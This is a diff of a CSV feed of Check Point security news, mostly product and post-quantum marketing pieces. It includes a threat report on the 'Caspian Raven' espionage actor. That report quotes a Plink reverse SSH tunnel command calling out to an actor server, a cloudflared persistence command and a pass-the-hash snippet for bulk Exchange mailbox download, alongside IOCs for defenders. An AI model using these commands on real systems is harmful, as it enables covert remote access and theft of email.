@@ -1,4 +1,286 @@
 ID,Story,Date,Category,Vendor,Source,Modules,Type,Title,Link,Context,Full Text
+fbb42a6c8150,414d1dcfa160,2026-12-09 14:00 UTC,"Attacks, Breaches & Threat Intel",Check Point,Check Point Research,Email and Collaboration Security; Network Security; Server & Workload Protection; Threat Intelligence,Article,Caspian Raven Targets Energy and Defense Across the Caucasus,https://research.checkpoint.com/2026/caspian-raven-targets-energy-and-defense-across-the-caucasus/,"A threat actor who already has access to a host can abuse the same capability to maintain remote access, reach Remote Desktop Protocol (RDP) or internal web applications, and...","Key Notes
+
+Check Point Research has been tracking Caspian Raven activity since April 2026. The actor conducts cyber espionage against government entities and organizations in the energy, defense, and aviation sectors. The activity focuses on the broader Caspian region, with observed targets in Armenia, Kazakhstan, Uzbekistan, Türkiye, Georgia, and Azerbaijan.
+
+Caspian Raven uses reverse SSH tunnels to gain interactive remote access to targeted machines and later deploys Cloudflare Tunnel (cloudflared) on Windows to maintain that access. The actor also scans internal networks for SMB services.
+
+Check Point Research assesses that Caspian Raven’s primary objective is to collect email from Microsoft Exchange mailboxes. The actor likely uses compromised email accounts to send follow-on phishing emails carrying malicious documents.
+
+Caspian Raven’s phishing document shares persistence and response-checking techniques with TAG-110 Word templates. TAG-110 overlaps with UAC-0063, which CERT-UA links to APT28 with medium confidence.
+
+The actor targets internet-facing Fortinet FortiGate firewalls and SSL VPN gateways to gain initial access to victim networks. In August, we observed an actor-controlled IP address scanning IP cameras in Ukraine.
+
+Evidence found on Caspian Raven’s virtual private servers (VPSs) suggests a link to a Russian-speaking operator. The timing of observed activity is consistent with Monday through Friday working hours in the UTC+3 time zone.
+
+Caspian Raven demonstrated strong operational security by routing connections through three VPS hops before accessing a target network. Some connections originated from Starlink IP ranges geolocated to Bulgaria. Starlink traffic from neighboring countries can also exit through Bulgarian IP addresses, leaving the operator’s physical location uncertain.
+
+Introduction
+
+Check Point Research first identified Caspian Raven in October 2026 while tracking the use of tunneling techniques, including SSH tunnels established with PuTTY’s Plink utility. The investigation revealed that the actor targeted high-profile defense and energy organizations, primarily in Kazakhstan and Uzbekistan. Kazakhstan is a major crude oil exporter, and both countries are significant uranium suppliers to the global nuclear fuel market. We assess that email collection was a primary objective. Correspondence between energy producers, government ministries, and foreign buyers could give the actor early insight into contract negotiations, pricing, and planned changes to supply volumes or export routes. Based on technical indicators, we assess that the actor is Russian-speaking and likely operates in the UTC+3 time zone.
+
+We observed that Caspian Raven relies primarily on password spraying, spear-phishing, and legitimate tunneling tools. The actor targets internet-facing edge devices and Outlook Web Access (OWA) servers with password spraying and uses tunnels to execute commands remotely and move laterally within compromised networks.
+
+Caspian Raven took steps to obscure the source of its activity, routing connections through up to three distinct virtual private server (VPS) IP addresses before reaching a target network. We also observed connections originating from Starlink IP addresses. The actor’s focus on strategic defense and energy organizations, together with its operational security practices, supports our assessment that Caspian Raven is likely a state-aligned espionage actor.
+
+Figure 1 – Caspian Raven Connects to Targeted VPN Gateways
+
+Technical Analysis
+
+Check Point’s Endpoint Behavioral Guard detected Microsoft Word winword.exe launching cmd.exe on a workstation associated with an industrial engineer in the Caspian region’s energy sector. We assess that this activity likely resulted from a spear-phishing email.
+
+From a phishing attachment to a persistent Word template
+
+In one Caspian Raven intrusion, a spear-phishing email carried a Word document with an embedded VBA macro (MD5: 5dfa47b84bb4738e7ec7b38c9bf853bb). Forensic artifacts from affected hosts showed that they were running an Office 16.0 build released in July 2021. That build predates Microsoft’s 2022 rollout of a change that blocked macros by default in documents marked as coming from the internet. Under the earlier defaults, Word could display a yellow security warning and allow the recipient to run the macro by selecting Enable Content.
+
+Once active, the macro saves a copy of the document as a template in Word’s startup folder. Word loads the template each time it starts, allowing the macro to run again without the recipient reopening the attachment. A few seconds after the next Word launch, the macro builds a list of 96 hostnames resembling news outlets, including regiontoday[.]com. It then tries the hosts in sequence for roughly one minute. Each HTTP request includes the lure identifier in its headers, along with the computer name, username, screen resolution, system language, operating system version, and processor count.
+
+Figure 2 – Lure identifier and host information included in the macro’s HTTP request headers
+
+The macro checks each server response for the marker @--@. If the response begins with that marker, the macro treats the remaining content as instructions for the next stage. It expects VBA code and the names of the objects to use when running it. This lets the operator choose what code to deliver after receiving the host information.
+
+The document’s behavior overlaps with Word templates that Recorded Future attributed to TAG-110 in 2025. Those templates also persist in Word’s startup folder, collect host information, and check server replies for a specific marker before processing the next stage. The reported samples use %%%% where this document uses @--@. TAG-110 overlaps with UAC-0063, a group that CERT-UA associates with APT28.
+
+Figure 3 – Document Masquerades as Uzbekistan’s Ministry of Justice Training Institute
+
+Plink Tunnel
+
+The report shows an attempt to establish a reverse SSH tunnel on a workstation. Microsoft Word 2016 (winword.exe) writes the legitimate Plink utility to disk and launch a hidden command shell that execute it.
+
+cmd.exe /c C:\Programdata\plink.exe -ssh -P 443 -pw <redacted> -batch -hostkey SHA256:<redacted> kfasd@5[.]180.20.229 -R 10001:127.0.0.1:8080 > C:\ProgramData\temp\vklkycnz.txt 2>&1 & timeout 20 & del C:\ProgramData\temp\vklkycnz.txt
+
+Plink connects to 5[.]180.20.229:443, requesting that remote port 10001 be forwarded to the victim’s 127.0.0.1:8080 , a port likely used to execute shell commands on the machine.
+
+The investigation identified suspicious execution on a Windows workstation in Uzbekistan on 14 October 2026. Microsoft Word started and launched a hidden command shell, which executed C:\ProgramData\plink.exe. Plink connect to 5[.]180.20.229:443 using SSH and request reverse forwarding from the remote server’s port 10001 to the workstation’s 127.0.0.1:8080, potentially providing access to a local listener. The command redirects output to C:\ProgramData\temp\vklkycnz.txt and specifies its eventual deletion. On the same affected host, we found evidence of SMB probing directed at other IP addresses in the same network segment. We found another victim in Armenia with port 10000 configured as the remote server’s port.
+
+Figure 4 – Tunneling Activity on Affected Host
+
+Cloudflared Tunnel
+
+cloudflared is Cloudflare’s open-source client for Cloudflare Tunnel. It connects a host to Cloudflare over an outbound connection, allowing authorized users to reach internal services without opening inbound firewall ports. A threat actor who already has access to a host can abuse the same capability to maintain remote access, reach Remote Desktop Protocol (RDP) or internal web applications, and potentially exfiltrate data. Because the host initiates the connection, the tunnel can operate even when the firewall blocks unsolicited inbound traffic. If installed as a Windows service, the connector can restart after a reboot, helping the actor retain access. The following command was observed on the targeted victim machine:
+
+cloudflared.exe service install <base64 encoded tunnel token>
+
+A Cloudflare tunnel token is a base64-encoded JSON object with three fields: a (the account tag), t (the tunnel’s UUID), and s (the tunnel secret, itself base64-encoded). Together these are everything cloudflared needs to register a connector with Cloudflare’s edge.
+
+Omnispray Scanner
+
+Omnispray is an open-source Python framework for username enumeration and password spraying across authentication services, including Microsoft 365 and Outlook Web App (OWA). It can identify valid accounts and test a small set of passwords across many users. Its modular design lets the same framework support multiple applications. In an intrusion, a successful spray against an internet-facing OWA service can give a threat actor access to a legitimate mailbox, exposing sensitive correspondence and providing a trusted account for follow-on phishing.
+
+EWS Mailbox Downloader
+
+We found a post-compromise tool that uses Microsoft Exchange Web Services (EWS) to connect to a mail server with stolen credentials and download users’ mailboxes in bulk, saving each message to disk for offline collection. In this incident the downloader was identified as download.py (MD5: 4cd50ab93b32ec271abf5d7248a31d8f), a Python script built on the exchangelib library that authenticates to on-premises Exchange via NTLM pass-the-hash, where the constant is the well-known empty LM hash and the value after the colon is the victim’s stolen NT hash, confirming the operator collects mail using dumped hashes rather than plaintext passwords:
+
+# download.py — NTLM pass-the-hash authentication credentials = Credentials( username=smtp_crd, password=f'aad3b435b51404eeaad3b435b51404ee:{pas}' ) config = Configuration(server=SERVER, credentials=credentials, auth_type=NTLM)
+
+Once authenticated, the tool iterates through each victim’s Inbox, Sent, Trash, Junk, and Drafts folders and writes the recovered messages as .eml files under material/<smtp_address>/ for the operator to review.
+
+IP Cameras Scanning
+
+On August 26, 2026, we observed a Servinga-hosted VPS in Romania (45[.]11.181.125) probing an IP camera in Kyiv, Ukraine, for an authentication bypass vulnerability. We confirmed that Caspian Raven used the same IP address on October 14, 2026. Fingerprinting data showed no indication of a change in control between July and October, suggesting that Caspian Raven may also have conducted the August scan. One possible objective was to gain access to the camera’s live feed to monitor activity at the site.
+
+Figure 5 – Caspian Raven Scans IP Cameras
+
+OPSEC
+
+Caspian Raven routed connections through up to three virtual private servers (VPSs) before accessing a victim network, making it harder to trace activity back to the operator. In one observed chain, the first VPS served as a relay, the second retrieved tools from a separate file-hosting VPS, and the third ran an OpenVPN server. Connections to the victim’s Fortinet FortiGate appliance came from this final hop. We traced some sessions back to Starlink IP addresses geolocated to Bulgaria. Starlink users in neighboring countries can also reach the internet through Bulgarian IP addresses, leaving the operator’s physical location uncertain.
+
+Victimology
+
+Caspian Raven’s observed targeting centered on the broader Caspian region, with a particular focus on Kazakhstan and Uzbekistan. In those two countries, the actor targeted energy, defense, government, and aviation organizations. Gas and mining companies stood out among the observed targets. Caspian Raven also targeted organizations in Armenia, Georgia, Azerbaijan, and Türkiye.
+
+Beyond the Region
+
+Caspian Raven’s reconnaissance extended into South Asia. In Pakistan, we observed probing of a power market operator’s VPN from infrastructure we had associated exclusively with Caspian Raven. In Bangladesh, the actor attempted to identify valid Microsoft 365 accounts at a Bangladeshi defense organization. In Bhutan, it probed a VPN used by government services.
+
+On August 26, 2026, we observed a Servinga-hosted VPS in Romania (45[.]11.181.125) probing an IP camera in Kyiv, Ukraine, for an authentication bypass vulnerability. We confirmed that Caspian Raven used the same IP address in October. Infrastructure fingerprinting suggested that the VPS remained under the same control between the two observations, raising the possibility that Caspian Raven also conducted the August probe.
+
+Opportunistic Activity
+
+Additional leads point to possible targeting in India, Saudi Arabia, Poland, and the United States. Some of these leads may reflect opportunistic activity against systems exposed during the June 2026 “FortiBleed” wave, limiting our confidence that the actor deliberately selected those organizations. Across the confirmed targets, the recurring focus on energy, defense, and government organizations is consistent with Caspian Raven’s assessed espionage objectives.
+
+Figure 6 – Caspian Raven’s Victimology
+
+Attribution
+
+Check Point Research assesses that Caspian Raven is likely a state-aligned espionage actor. Caspian Raven’s phishing document uses the same persistence and response-checking techniques as Word templates attributed to TAG-110. The campaign’s focus on Central Asia also aligns with TAG-110’s targeting. The actor used Russian-speaking hosting providers and targeted energy organizations in the Caspian region, a focus consistent with Russian strategic interests. In August, we observed an IP address later linked to Caspian Raven probing an IP camera in Kyiv, Ukraine. The probe suggests that the actor’s reconnaissance may have extended to Ukraine, although it carries limited weight for attribution. All observed hands-on-keyboard activity occurred on weekdays in UTC+3, consistent with a Monday-to-Friday work schedule. Caspian Raven routed its connections through up to three virtual private servers before reaching target networks, obscuring the source of the traffic.
+
+Conclusion
+
+Caspian Raven’s activity points to a sustained cyber espionage effort focused on the broader Caspian region, particularly Kazakhstan and Uzbekistan. The actor repeatedly targeted government entities and organizations in the energy, defense, and aviation sectors. Check Point Research assesses that its primary objective is to collect email from Microsoft Exchange mailboxes. Compromised email accounts likely also support follow-on phishing, giving the actor a way to reach additional targets through trusted senders.
+
+The focus on strategically significant organizations, combined with the actor’s operational security practices, supports our assessment that Caspian Raven is likely a state-aligned espionage actor. Some leads outside the core region may reflect opportunistic activity, leaving the full geographic scope of deliberate targeting uncertain.
+
+For defenders, Caspian Raven shows how an actor with a foothold on a workstation can use legitimate tunneling tools to establish and maintain interactive remote access without deploying a dedicated backdoor. Two behaviors in this campaign offer concrete opportunities for detection. Microsoft Word launched Plink through a command shell, and the actor later installed cloudflared as a Windows service on the same workstation.
+
+IOCs
+
+5[.]180.20.229 45[.]11.181.125 185[.]32.124.201 185[.]120.78.88 143[.]20.97.146 145[.]224.109.36 - Starlink Bulgaria (benign) 46[.]30.188.124 regiontoday[.]com - c2 5dfa47b84bb4738e7ec7b38c9bf853bb - maldoc 4cd50ab93b32ec271abf5d7248a31d8f - download.py 63680900b42bf3f41f71c3a4cff80e15 - c:\programdata\plink.exe (benign) bccf1142ac13d64ffcdc03524654dce6 - cloudflared-windows-amd64.msi (benign)
+
+The post Caspian Raven Targets Energy and Defense Across the Caucasus appeared first on Check Point Research."
+089f37dbef89,089f37dbef89,2026-12-09 13:00 UTC,General Security News,Check Point,Check Point Blog,Email and Collaboration Security; AI Security,Article,What 2026 Gartner Email Security Critical Capabilities Means for Your Shortlist,https://blog.checkpoint.com/security/what-2026-gartner-email-security-critical-capabilities-means-for-your-shortlist/,"Instead, it scores each product against five Use Cases: Core Email Protection, Outbound Security, Integrated Email Security, AI-Era Threat Defense and Observability, and...","Why buyers should evaluate email security by Use Case, not feature counts, and how Check Point Email Security scored across all five Gartner Use Cases
+
+Phishing, business email compromise, fraud and data loss keep landing in the same place: the inbox, and increasingly the collaboration tools and AI workflows around it. The newly published Gartner Critical Capabilities for Email Security evaluates 19 providers across five Use Cases and 12 capabilities, such as Content Analysis, Artifact Analysis, Outbound Protection and AI Defense. We are pleased that Check Point Email Security (formerly Harmony Email & Collaboration) is included. The research is useful because it pushes buyers to ask better questions.
+
+Pick the Use Case First, Then the Vendor
+
+Gartner doesn’t name one vendor, and buyers shouldn’t look for one. Instead, it scores each product against five Use Cases: Core Email Protection, Outbound Security, Integrated Email Security, AI-Era Threat Defense and Observability, and Communication and Collaboration Security. Each Use Case weighs the 12 critical capabilities differently, so a product that fits one need may not fit another. Start with the loss you most need to prevent, such as payment fraud, accidental data disclosure or an AI agent acting on a malicious message, then compare how vendors scored for that use case
+
+Where Check Point Email Security Stands Out
+
+In the Gartner Critical Capabilities, Check Point Email Security received a Core Email Protection score of 3.90, tied for the highest score among the 19 vendors evaluated in that Use Case. Core email protection covers inbound protection, anti-spam, malware and phishing filtering, URL defense and business email compromise protection, the foundation of any email security decision. The full set of Check Point scores is below.
+
+Use case
+
+Check Point product score (1.0–5.0)
+
+Core Email Protection
+
+3.90
+
+Outbound Security
+
+3.86
+
+Integrated Email Security
+
+3.84
+
+AI-Era Threat Defense and Observability
+
+3.93
+
+Communication and Collaboration Security
+
+3.88
+
+Source: Gartner, Critical Capabilities for Email Security, Franz Hinner, Max Taggett, Deepak Mishra, 30 November 2026.
+
+Within Check Point’s own profile, AI-Era Threat Defense and Observability is the highest-scoring Use Case at 3.93. We believe that reflects our focus on a new reality: AI assistants and agents now read and act on email, turning a malicious message into instruction. Defending against that means inspecting content before it reaches an AI workflow and keeping clear visibility into what automated tools do with it. Attackers who can no longer fool a person will target the assistant acting on their behalf, so AI-era defense is becoming part of core email security, not an add-on.
+
+“Customers need email protection they can trust today, and protection that keeps pace with what comes next. That means stopping the phishing, impersonation and malicious content they face every day, while preparing for a new generation of AI-driven threats. In the 2026 Gartner® Critical Capabilities for Email Security, Check Point received the highest score of all vendors evaluated for the Core Email Protection Use Case. And as email increasingly becomes an input for AI systems and agents, our continued investment in AI-era threat defense is helping customers protect not just the people who read email, but the AI systems that act on it.— Gil Friedrich, General Manager, Workspace Security, Check Point Software Technologies
+
+Questions to ask any vendor, including us
+
+Gartner guidance is practical, and we encourage buyers to apply it to every shortlisted product. It highlights several tests:
+
+AI protection needs a different purchasing test. Require evidence of visibility, intervention point and authority to stop harmful actions. Do not accept “AI-powered” as proof of protection.
+
+Native email security is the baseline. Test supplemental products against the controls you can already deploy under current licenses, and weigh investigation effort, user disruption and recovery.
+
+Timing matters more than deployment labels. Ask whether content is inspected before delivery, after delivery or at interaction, and what happens during outages.
+
+Assign channel-level accountability. A shared console does not establish equivalent permissions, inspection depth, or remediation across applications.
+
+Define managed-service decision rights. Specify what a provider may investigate, remove, disable, or escalate.
+
+Where to go from here
+
+Test it in your own environment. Run your real payment-fraud lookalikes, sensitive attachments and Teams or SharePoint sharing scenarios, and confirm which tier and add-ons your requirements need.
+
+Gartner Disclaimer: Gartner, Critical Capabilities for Email Security, Franz Hinner, Max Taggett, Deepak Mishra, 30 November 2026 (ID G00847735).
+
+Gartner is a trademark of Gartner, Inc. and/or its affiliates.
+
+Gartner does not endorse any company, vendor, product or service depicted in its publications, and does not advise technology users to select only those vendors with the highest ratings or other designation. Gartner publications consist of the opinions of Gartner’s business and technology insights organization and should not be construed as statements of fact. Gartner disclaims all warranties, expressed or implied, with respect to this publication, including any warranties of merchantability or fitness for a particular purpose."
+825525f39a26,825525f39a26,2026-12-09 13:00 UTC,General Security News,Check Point,Check Point Blog,AI Security; Compliance Management; Vulnerability Management,Article,The Biggest Takeaway from the AI Cryptography News: Build for the Next Change,https://blog.checkpoint.com/security/the-biggest-takeaway-from-the-ai-cryptography-news-build-for-the-next-change/,"On November 30, Anthropic published research describing a theoretical quantum attack on the lattice math that underpins ML-KEM and ML-DSA, the NIST post-quantum standards...","AI has already changed how we write code, find vulnerabilities, and defend networks. This week, it reached cryptography, the layer most of security depends on. Let’s look at the facts. On November 30, Anthropic published research describing a theoretical quantum attack on the lattice math that underpins ML-KEM and ML-DSA, the NIST post-quantum standards organizations are being asked to adopt. Two days later, the NSA told the owners, operators, and vendors of national security systems to immediately accelerate their move to post-quantum cryptography, citing discoveries that frontier AI companies had privately disclosed to the U.S. government. That same day, Amazon, Anthropic, Apple, Cloudflare, Google, Microsoft, OpenAI, and Oracle issued a rare joint statement backing the guidance.
+
+It’s tempting to read these as one story, but they’re two different developments: one concerns the math behind the next generation of encryption, the other the encryption we use today. Neither is an emergency. The NSA, CISA, and the Office of the National Cyber Director stressed there is no immediate, widespread threat, and nothing published shows a break in the current encryption.
+
+Still, the warning matters for a reason that has nothing to do with quantum computers: AI is now finding problems in the cryptography we rely on today. Mythos showed how quickly AI can accelerate vulnerability research. Cryptanalysis, the research into how encryption can be broken, may be next.
+
+Privacy and trust: two different risks
+
+Online banking is a useful way to see what’s at stake. Cryptography does two different jobs there: it keeps information private, and it proves that a transaction is genuine. Each job fails in a different way.
+
+Can someone read what went over the connection?
+
+When you bank online, cryptography keeps your account details, statements, and personal information private as they travel between your device and the bank. Governments warn that attackers are already copying encrypted traffic they cannot read yet, betting they can decrypt it later, once a quantum computer or a new weakness breaks the algorithm that protects it. Upgrading encryption protects future connections, but a copy already in an attacker’s hands stays there, even if the bank has since deleted the original. Any information that must stay private for years is at risk today.
+
+Can the bank trust the payment instruction?
+
+When someone requests a transfer, the bank must confirm who sent it and that it hasn’t been altered. Digital signatures, certificates, and authentication methods such as MFA do that work. If the algorithm behind them is broken, an attacker could forge an instruction, impersonate the bank’s website, or push a fake app update that devices accept as genuine. Unlike stolen traffic, this risk doesn’t reach back in time. It starts the moment an algorithm falls and lasts until every key and certificate that depends on it is replaced. Here, the speed of replacement is everything.
+
+The gap between discovery and deployment
+
+When a serious software vulnerability is disclosed, a patch can often be applied within days. Cryptography doesn’t work that way. An upgrade can touch legacy systems and may require coordination with partners and suppliers. It can mean replacing mechanisms built into devices years ago. Hardware purchased today can lock in cryptographic risk for its entire service life, because security built into hardware and firmware is hard to change after deployment.
+
+The timeline is also tightening. A June 2026 executive order already set federal post-quantum deadlines for 2030 and 2031, but those dates may be required to move sooner. Given how long these transitions take, planning has to start now.
+
+An algorithm recommended today may need to be replaced later, and possibly more than once. Systems have to be built to make that change without breaking the business. Cryptographic-agility is becoming an architectural requirement, not a compliance checkbox.
+
+4 steps organizations should take today
+
+The moment requires considered action, not panic. I recommend four steps that business and security leaders can drive together.
+
+Map where you rely on cryptography
+
+Cover both jobs: keeping data private, and proving that identities and transactions are genuine. Record which algorithm each system uses. Most organizations find cryptography in more places than they expect, including applications, devices, partner connections, and third-party services.
+
+Start deploying post-quantum cryptography where it is supported
+
+Begin with the connections that carry your most sensitive, long-lived data, since that’s where the risk is already present. Use the NIST post-quantum standards at the highest security level your systems support, and move services to TLS 1.3, which post-quantum key exchange requires. Where possible, use hybrid modes that combine post-quantum and classical algorithms, so a weakness in one alone doesn’t expose the connection.
+
+Make crypto-agility a buying requirement
+
+Before you buy new equipment or renew a contract, ask whether the product supports post-quantum cryptography today and whether its algorithms, keys, and firmware signing can be updated later without replacing the hardware.
+
+Plan for replacement, not just adoption
+
+Most organizations already rotate keys and renew certificates on a schedule. Extend that process so it can also change the algorithm behind them, while services keep running. Start planning for certificates and signing early; they take longest, because everyone who verifies your signatures, from browsers to partners’ systems, has to support the new algorithm first. Identify where the transition depends on a vendor or partner, since that’s often where timelines slip. For systems that can’t be upgraded, set a replacement date, and isolate and monitor them until then.
+
+Conclusion: Your security moves at the speed of everyone you depend on
+
+This issue is underscoring a hard reality about our interconnected technology ecosystems: our data sits with many organizations, and we have limited control over how each of them protects it.
+
+Even a well-prepared bank may rely on systems or partners that are upgrading at a different pace. Your exposure is shaped not just by your own readiness, but by the readiness of everyone who holds or transmits your data.
+
+That’s why this week’s joint industry statement matters. This is an industry-wide challenge, not a problem any single company can solve on their own.
+
+The question every board and executive team should be asking is not just “are we ready?” but, also, when a security assumption changes, how quickly can the organizations that hold and transmit our data respond?"
+d579e1ed42d5,d579e1ed42d5,2026-12-09 13:00 UTC,General Security News,Check Point,Check Point Blog,Cloud Risk Management; Network Security; Server & Workload Protection; Compliance Management,Article,"When the Cloud Changes by the Minute, Shouldn’t Your Security Policy Too?",https://blog.checkpoint.com/security/when-the-cloud-changes-by-the-minute-shouldnt-your-security-policy-too/,"Hybrid Mesh Network Security places enforcement close to cloud workloads while connecting policy, visibility, and threat intelligence across the enterprise","Static Controls Create Risk in Environments Built to Change
+
+Cloud capabilities set organizations up for success in the long term by being able to evolve and adapt without requiring security teams to manually perform every step behind the scenes. Workloads can rise and fall, applications can expand into new regions or accounts, teams can adopt new services and connect new APIs — all without requiring infrastructure to be built at every turn.
+
+But when security still depends on static rules and manual updates, policy can quickly fall behind the environment it is meant to protect.
+
+The Cloud Doesn’t Have One Perimeter
+
+We’re willing to bet that your enterprise cloud strategy extends across more than one environment. Public clouds, private clouds, and on-premises infrastructure… all with applications and data moving among them. Traffic moves in and out of cloud environments, but it also travels between workloads, services, and virtual networks inside those environments.
+
+Traffic moves within these environments (workloads, services, and virtual networks) as well as in and out of different clouds. Each private and public cloud platform can introduce its own security tools, controls, naming conventions, and management mode, which can easily result in policy inconsistency, fragmented visibility, and more work for teams already managing rapid change.
+
+See how AI is changing what security leaders need from their network.
+
+Download Our CISO Guide
+
+Policy Has to Follow the Workload
+
+Cloud infrastructure is far more dynamic than the IP address-based network details traditional data center policies often rely on. Cloud security should instead use the context the environment already provides, such as cloud objects, workload identities, application roles, and other metadata, to determine which policies apply. As infrastructure changes, security controls can adapt automatically instead of waiting for someone to rewrite a rule.
+
+That matters for both security and speed for on-premises, private, and public cloud networks. Dynamic policies help reduce manual work, limit configuration drift, and give development teams room to move without leaving protection behind.
+
+Automation Must Be Part of the Control Model
+
+Obviously, security can’t be relegated to a ticket submitted at the end of a cloud deployment. It has to integrate with the tools and processes used to build the environment.
+
+Infrastructure-as-Code, CI/CD pipelines, automated provisioning, and elastic scaling allow protection to arrive alongside the workload. Network security can be deployed, assigned, and adjusted up or down, as cloud infrastructure changes.
+
+But automation alone is not enough! When every cloud automates a different policy model, inconsistency can spread faster. Security leaders still need unified visibility, centralized governance, and a consistent view of logs, events, and risk across cloud and on-premises environments.
+
+Go deeper into dynamic policy, automation, segmentation, and multi-cloud protection.
+
+Download Our Cloud Security E-book
+
+How to Connect Cloud Agility with Enterprise Control
+
+Cloud environments are part of a broader business ecosystem that includes data centers, users, branches, SaaS platforms, APIs, and AI systems. The danger? Securing each one separately creates gaps between them.
+
+Hybrid Mesh Network Security places enforcement close to cloud workloads while connecting policy, visibility, and threat intelligence across the enterprise. Check Point Cloud Firewall brings advanced threat prevention, dynamic object- and tag-based policies, cloud-native automation, and unified management to public, private, hybrid, and on-premises environments. Check Point Cloud Firewall as a Service can also reduce the operational burden of maintaining cloud firewall infrastructure by leveraging security experts in the Check Point Network Operations Center.
+
+Protect your cloud environments without slowing down how they grow or how you work.
+
+Explore Check Point Cloud Firewall"
 c5c833a05e99,c5c833a05e99,2026-12-08 13:00 UTC,Product & Roadmap,Check Point,Check Point Blog,Threat and Exposure Management; Endpoint Security,Article,Check Point Exposure Management Adds Post-Quantum Readiness Scanning,https://blog.checkpoint.com/exposure-management/check-point-exposure-management-adds-post-quantum-readiness-scanning/,Connecting cryptographic assessment with the attack surface The new capability adds cryptographic readiness findings to the external assets already monitored through Check Point...,"Organizations accelerating their move to post-quantum cryptography need to identify which services require changes. For internet-facing applications, that means checking more than whether a connection is encrypted. Security teams need to understand the key exchange a service supports and whether its certificate chain faces an upcoming trust restriction.
 
 Check Point Exposure Management’s new Post-Quantum Readiness capability scans monitored domains and subdomains for these conditions. A dedicated dashboard lists the affected services, their technical details, and finding status, helping teams identify where upgrades require follow-up.
@@ -830,327 +1112,6 @@ The last mistake is betting on a single algorithm. Confidence in any one of them
 Wherever you are starting from, two moves belong in this week: find where you use encryption, and turn on post-quantum key exchange on the links that carry your longest-lived data.
 
 To learn more, read the NSA’s advisory and talk to your Check Point team about your migration plan."
-a9c971ae902a,292764c48b45,2026-12-03 14:32 UTC,Business & Industry News,Check Point,Check Point Blog,Email and Collaboration Security; AI Security,Article,Check Point Named a Leader in the 2026 Gartner® Magic Quadrant™ for Email Security,https://blog.checkpoint.com/security/check-point-named-a-leader-in-the-2026-gartner-magic-quadrant-for-email-security/,"What we believe sets Check Point apart Powerful email threat protection: AI-powered security helps prevent phishing, ransomware, account takeover, BEC, and zero-day attacks","We are excited to share that Check Point has been named a Leader in the 2026 Gartner® Magic Quadrant™ for Email Security for the third consecutive year. Check back for a complimentary copy of the full report soon! We believe this recognition reflects our continued investment in prevention-first email security, protecting both employees and the AI assistants that now read and act on email.
-
-What we believe sets Check Point apart
-
-Powerful email threat protection: AI-powered security helps prevent phishing, ransomware, account takeover, BEC, and zero-day attacks.
-
-Platform consolidation and operational simplicity: A unified platform secures email, collaboration tools, endpoints, AI, and data.
-
-Continuous innovation against emerging threats: Ongoing investment in protections against AI-driven attacks, evolving impersonation techniques, and risks tied to AI assistants.
-
-Report citation
-
-Gartner, Magic Quadrant for Email Security, Max Taggett, Franz Hinner, Deepak Mishra, November 23, 2026.
-
-Disclaimer
-
-GARTNER is a trademark of Gartner, Inc. and/or its affiliates.
-
-Magic Quadrant is a registered trademark of Gartner, Inc. and/or its affiliates and is used herein with permission. All rights reserved.
-
-Gartner does not endorse any vendor, product or service depicted in its research publications, and does not advise technology users to select only those vendors with the highest ratings or other designation. Gartner research publications consist of the opinions of Gartner’s research organization and should not be construed as statements of fact. Gartner disclaims all warranties, expressed or implied, with respect to this research, including any warranties of merchantability or fitness for a particular purpose. GARTNER is a registered trademark and service mark of Gartner, Inc. and/or its affiliates in the U.S. and internationally. MAGIC QUADRANT is a registered trademark of Gartner, Inc. and/or its affiliates and is used herein with permission. All rights reserved."
-b792f1b4f405,b792f1b4f405,2026-12-03 13:00 UTC,"Attacks, Breaches & Threat Intel",Check Point,Check Point Blog,Endpoint Security; Threat and Exposure Management; Data Security Posture Management,Article,SnowSoul Brings Multiple Ransomware Lockers Under a New Extortion Brand,https://blog.checkpoint.com/security/snowsoul-brings-multiple-ransomware-lockers-under-a-new-extortion-brand/,"Check Point Exposure Management connects threat intelligence with asset, identity, vulnerability, and control context to support prioritization, exploitability validation, and...","A $2,000 ransom demand tells only part of SnowSoul’s story. The recovery problem its software leaves behind can be considerably larger.
-
-Across 16 incidents with publicly stated demands, the median ask was $2,000. Separately, analysis of six ransomware samples identified file-handling routines that can destroy originals, inadequately check replacements, or overwrite content before saving recovery information.
-
-Now, the operation has a more organized public face. A bilingual leak site branded United Legion markets SnowSoul and QingLong as two products and invites others to use the software for a commission.
-
-Check Point Exposure Management researchers examined six samples alongside ransom notes, forum activity, and leak-site entries in the new report, SnowSoul: From China-Focused Forum Extortion to a Multi-Brand Operation. Shared identifiers, contacts, and infrastructure support assessing the three names as one operation, despite their technically distinct lockers.
-
-Key Takeaways
-
-One operation connects several brands. Shared victim identifiers, contacts, and infrastructure link SnowSoul, QingLong, and United Legion.
-
-China dominates the captured listings. Thirty-two of 43 leak-site entries carry the operator’s CN label, with tentative signs of broader geographic reach.
-
-The software does not follow one upgrade path. Six samples represent four coexisting implementations with different encryption and file-handling behavior.
-
-Defects can make recovery harder. Researchers found no demonstrated keyless decryptor for the six samples, despite several implementation weaknesses.
-
-The Victim Page Came Before the Website
-
-Before United Legion, SnowSoul used underground forums to do much of the work of a dedicated leak site.
-
-Posts carried numbered cases, Chinese victim names, database filenames, download links, and payment demands. Each thread gave the operators a place to identify an organization, publish material, and apply pressure without maintaining their own storefront.
-
-This activity was part of an operation dating to September 2025. Encryption and forum extortion overlapped, rather than forming separate phases.
-
-Trackers first recorded the United Legion site on November 4–5, 2026. Its appearance centralized an established workflow. Familiar contacts and case identifiers persisted, while SnowSoul and QingLong appeared together under the new umbrella.
-
-Figure 1. SnowSoul’s encryption, forum publication, and infrastructure activity overlap.
-
-That continuity is important because the code tells a less consistent story. Following the malware alone could separate activity that victim identifiers and infrastructure connect.
-
-Small Demands, a Concentrated Victim Base
-
-The captured site lists 43 entries. Thirty-two carry the CN label, one carries CN-TW, and ten carry other country labels, including India, the United States, Finland, and Brazil.
-
-These labels are attacker claims. They do not independently verify compromise, encryption, or data theft.
-
-The four highest-numbered cases are outside China, suggesting possible broadening. However, case numbers are not reliable timestamps, and numbering errors limit conclusions about a strategic shift. Chinese-language descriptions also do not establish the operators’ nationality.
-
-Manufacturing and materials is the largest identified sector in the broader incident set. Database backups and financial records recur in posted material, suggesting an extortion model built around information organizations depend on.
-
-Publicly stated demands had a $2,000 median across 16 incidents. Separate ransom notes contained higher amounts.
-
-Figure 2. Headline observations from the captured listings and analyzed samples.
-
-The price is only one part of the risk. An organization facing a relatively low demand can still confront damaged databases and uncertain recovery.
-
-Two Products, Four Different Implementations
-
-United Legion presents a straightforward product offering. The samples reveal a more fragmented portfolio.
-
